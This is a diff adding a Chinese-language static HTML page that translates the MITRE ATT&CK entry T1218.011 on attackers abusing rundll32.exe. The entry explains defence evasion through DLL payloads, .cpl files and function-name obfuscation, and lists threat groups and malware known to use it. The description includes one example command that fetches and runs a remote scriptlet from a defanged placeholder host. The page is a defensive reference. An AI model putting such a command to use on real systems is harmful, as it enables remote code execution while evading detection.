@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>System Binary Proxy Execution: Rundll32 — ATT&amp;CK v20 中文版</title>
+<link rel="stylesheet" href="../css/bootstrap.min.css">
+<link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+<div class="container-fluid attack-website-wrapper d-flex flex-column ">
+<div class="row sticky-top flex-grow-0 flex-shrink-1">
+<header class="col px-0">
+<nav class="navbar navbar-expand-lg navbar-dark">
+  <a class="navbar-brand" href="../index.html">ATT&amp;CK® <span class="brand-ver">v20</span> <span class="brand-zh">中文版</span></a>
+  <div class="collapse navbar-collapse">
+    <ul class="nav nav-tabs ml-auto"><li class="nav-item"><a class="nav-link" href="../index.html">首页</a></li><li class="nav-item"><a class="nav-link" href="../matrices/index.html">矩阵</a></li><li class="nav-item"><a class="nav-link" href="../tactics/index.html">战术</a></li><li class="nav-item"><a class="nav-link active" href="../techniques/index.html">技术</a></li><li class="nav-item"><a class="nav-link" href="../mitigations/index.html">缓解措施</a></li><li class="nav-item"><a class="nav-link" href="../datasources/index.html">数据源</a></li><li class="nav-item"><a class="nav-link" href="../datacomponents/index.html">数据组件</a></li><li class="nav-item"><a class="nav-link" href="../assets/index.html">资产</a></li><li class="nav-item"><a class="nav-link" href="../groups/index.html">群组</a></li><li class="nav-item"><a class="nav-link" href="../software/index.html">软件</a></li><li class="nav-item"><a class="nav-link" href="../campaigns/index.html">行动</a></li></ul>
+  </div>
+</nav>
+</header>
+</div>
+<div class="row flex-grow-1 flex-shrink-0">
+  <div class="sidebar-col col-xl-2 col-lg-2 col-md-12 pt-3">
+    <div class="sidebar-sticky">
+  <nav class="nav flex-column side-nav">
+    <div class="side-title">知识库</div>
+    <a class="nav-link" href="../index.html">首页</a><a class="nav-link" href="../matrices/index.html">矩阵</a><a class="nav-link" href="../tactics/index.html">战术</a><a class="nav-link active" href="../techniques/index.html">技术</a><a class="nav-link" href="../mitigations/index.html">缓解措施</a><a class="nav-link" href="../datasources/index.html">数据源</a><a class="nav-link" href="../datacomponents/index.html">数据组件</a><a class="nav-link" href="../assets/index.html">资产</a><a class="nav-link" href="../groups/index.html">群组</a><a class="nav-link" href="../software/index.html">软件</a><a class="nav-link" href="../campaigns/index.html">行动</a>
+    
+  </nav>
+</div>
+  </div>
+  <div class="tab-content col-xl-10 col-lg-10 col-md-12 pt-3 main-content">
+    <nav aria-label="breadcrumb"><ol class="breadcrumb"><li class="breadcrumb-item"><a href="../index.html">首页</a></li><li class="breadcrumb-item"><span class="bc-sep">›</span></li><li class="breadcrumb-item"><a href="index.html">技术</a></li><li class="breadcrumb-item"><span class="bc-sep">›</span></li><li class="breadcrumb-item">System Binary Proxy Execution: Rundll32</li></ol></nav>
+    <main class="main">
+<div class="card">
+        <h1>System Binary Proxy Execution: Rundll32</h1>
+        <p class="subtitle"><span class="badge id">T1218.011</span>
+        </p>
+        <table class="meta-table"><tr><td>编号</td><td>T1218.011</td></tr><tr><td>战术</td><td>隐蔽</td></tr><tr><td>适用平台</td><td>Windows</td></tr><tr><td>贡献者</td><td>Amir Hossein Vafifar; Casey Smith; Gareth Phillips, Seek Ltd.; James_inthe_box, Me; Ricardo Dias</td></tr><tr><td>版本</td><td>3.0</td></tr><tr><td>创建时间</td><td>2020年1月23日</td></tr><tr><td>最后修改时间</td><td>2026年5月12日</td></tr></table>
+        
+        <p class="tech-desc">攻击者可能滥用 rundll32.exe 代理执行恶意代码。使用 rundll32.exe 而非直接执行（即共享模块），可能避免触发安全工具，因为由于允许列表或正常运行产生的误报，这些工具可能不会监控 rundll32.exe 进程的执行。Rundll32.exe 通常与执行 DLL 载荷相关（例如 rundll32.exe {DLLname, DLLfunction}）。Rundll32.exe 还可通过未公开的 shell32.dll 函数 Control_RunDLL 和 Control_RunDLLAsUser 执行控制面板项文件（.cpl）。双击 .cpl 文件也会导致 rundll32.exe 执行。例如，ClickOnce 可通过 Rundll32.exe 代理。Rundll32 还可用于执行 JavaScript 等脚本。可使用类似如下语法：rundll32.exe javascript:&quot;..\mshtml,RunHTMLApplication &quot;;document.write();GetObject(&quot;script:https[:]//www[.]example[.]com/malicious.sct&quot;)&quot;。已观察到 Poweliks 等恶意软件使用此行为。威胁行为者还可能将合法、已签名的系统 DLL（例如 zipfldr.dll、ieframe.dll）与 rundll32.exe 结合使用，间接执行恶意程序或脚本，使其活动看起来更合法并规避检测。攻击者还可能滥用人 rundll32.exe 加载 DLL 函数名的方式，试图混淆恶意代码以逃避分析。作为 Windows 对各种字符集兼容性支持的一部分，rundll32.exe 在加载指定函数前会先检查宽字符/Unicode，再检查 ANSI 字符支持的函数（例如，给定命令 rundll32.exe ExampleDLL.dll, ExampleFunction，rundll32.exe 会先尝试执行 ExampleFunctionW，失败后尝试 ExampleFunctionA，然后才加载 ExampleFunction）。因此，攻击者可通过创建多个相同的导出函数名，并在无害的函数名后附加 W 和/或 A 来混淆恶意代码。DLL 函数也可通过序号导出和执行（例如 rundll32.exe file.dll,#1）。此外，攻击者可使用伪装技术（例如更改 DLL 文件名、文件扩展名或函数名）进一步隐藏恶意载荷的执行。</p>
+        
+        <h3>程序示例（40）</h3><ul><li>C0028 · 2015 Ukraine Electric Power Attack</li><li>S0045 · ADVSTORESHELL</li><li>G0073 · APT19</li><li>G0007 · APT28</li><li>G0022 · APT3</li><li>G0050 · APT32</li><li>G0082 · APT38</li><li>G0096 · APT41</li><li>G0143 · Aquatic Panda</li><li>S0438 · Attor</li><li>S0093 · Backdoor.Oldrea</li><li>S0606 · Bad Rabbit</li><li>S0268 · Bisonal</li><li>S0520 · BLINDINGCAN</li><li>G0108 · Blue Mockingbird</li><li>S0635 · BoomBox</li><li>S0204 · Briba</li><li>S1039 · Bumblebee</li><li>C0015 · C0015</li><li>C0018 · C0018</li><li>C0021 · C0021</li><li>G0008 · Carbanak</li><li>S0154 · Cobalt Strike</li><li>S0244 · Comnie</li><li>G0052 · CopyKittens</li><li>S0137 · CORESHELL</li><li>S0046 · CozyCar</li><li>G1034 · Daggerfly</li><li>S0255 · DDKONG</li><li>S1052 · DEADEYE</li><li>S0554 · Egregor</li><li>S0081 · Elise</li><li>S0082 · Emissary</li><li>S0634 · EnvyScout</li><li>S0568 · EVILNUM</li><li>S0512 · FatDuke</li><li>S0267 · FELIXROOT</li><li>G0046 · FIN7</li><li>S0143 · Flame</li><li>S0381 · FlawedAmmyy</li></ul><h3>缓解措施（1）</h3><ul><li>M1050 · 漏洞利用防护</li></ul><h3>检测策略（1）</h3><ul><li>DET0475 · Detection Strategy for T1218.011 Rundll32 Abuse</li></ul>
+        </div>
+    </main>
+  </div>
+</div>
+<div class="row flex-grow-0 flex-shrink-1">
+  <footer class="col footer">
+    依据 <a href="https://attack.mitre.org/versions/v20/" target="_blank">MITRE ATT&amp;CK v20</a> 网站内容翻译整理 ·
+    术语采用国内安全行业通行译法，无统一译名者保留英文 · 本页为离线静态页面
+  </footer>
+</div>
+</div>
+</body>
+</html>
